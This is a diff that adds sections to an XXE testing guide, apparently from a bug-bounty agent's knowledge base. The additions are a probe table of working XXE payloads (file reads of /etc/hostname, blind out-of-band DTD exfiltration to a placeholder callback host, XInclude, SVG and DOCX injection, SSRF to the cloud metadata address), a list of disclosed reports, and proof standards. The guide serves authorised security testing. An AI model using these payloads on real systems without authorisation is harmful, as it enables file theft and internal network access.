@@ -218,6 +218,47 @@ Targets: transform endpoints, reporting engines (XSLT/Jasper/FOP), xml-styleshee
 9. Combine with path traversal and deserialization where XML touches downstream systems
 10. Document exact parser behavior per stack; defenses must match real libraries and flags
 
+## Probe → signal
+
+Anywhere XML is parsed: SOAP, SAML, RSS/Atom, sitemap imports, SVG, Office
+documents (DOCX/XLSX/PPTX), XMP metadata in images, GPX/KML, and JSON endpoints
+that accept `Content-Type: application/xml` if you switch it.
+
+| Probe | Vulnerable signal |
+|---|---|
+| Content-type switch: send the JSON body as equivalent XML | parsed (errors mention XML) |
+| Internal entity: `<!DOCTYPE x [<!ENTITY t "BAZ42">]><r>&t;</r>` | `BAZ42` reflected → DTDs processed |
+| File read: `<!ENTITY t SYSTEM "file:///etc/hostname">` | file content reflected |
+| Blind OOB: `<!DOCTYPE x [<!ENTITY % p SYSTEM "http://<id>.oast/x.dtd"> %p;]>` | HTTP/DNS hit (then exfil via your DTD) |
+| Error-based: local DTD reuse (`/usr/share/yelp/dtd/docbookx.dtd`) to put file content in an error | content in error message (no egress needed) |
+| XInclude (no DOCTYPE control): `<x xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/hostname"/></x>` | content reflected |
+| SVG upload: `<svg ...><!DOCTYPE ...>` | content in rendered/processed output |
+| DOCX/XLSX: inject DOCTYPE into `word/document.xml` / `[Content_Types].xml`, re-zip | OOB hit when the document is processed |
+| SSRF via XXE: `SYSTEM "http://169.254.169.254/..."` | internal content |
+
+More in `exploitation/advanced_techniques` (XXE — advanced) and
+`search_payload_reference(query="xxe oob dtd", topic="xxe")`.
+
+## Real-world patterns
+
+`search_disclosed_reports(query="xxe <format>", vuln_class="xxe")`:
+
+- Starbucks #500515 — XXE on an ASPX endpoint.
+- X/Twitter #248668 — XXE in the SXMP processor.
+- DuckDuckGo #486732 — blind XXE bypassing an earlier fix.
+- Informatica #836877 — XXE through XMP metadata in a JPEG.
+- Semrush #312543 — XXE in Site Audit exposing files and directories.
+
+## Proof standard (Baz)
+
+- Harmless file read (`/etc/hostname`) or an OOB hit with your unique token; the full XML you sent.
+- For blind: your DTD file contents and the listener log showing the exfiltrated value.
+
+## Triage reality
+
+- Low: entity expansion without file/SSRF reach ("billion laughs" DoS — usually out of scope).
+- High/critical: file read, SSRF to internal/metadata, especially pre-auth.
+
 ## Summary
 
 XXE is eliminated by hardening parsers: forbid DOCTYPE, disable external entity resolution, and disable network access for XML processors and transformers across every code path.
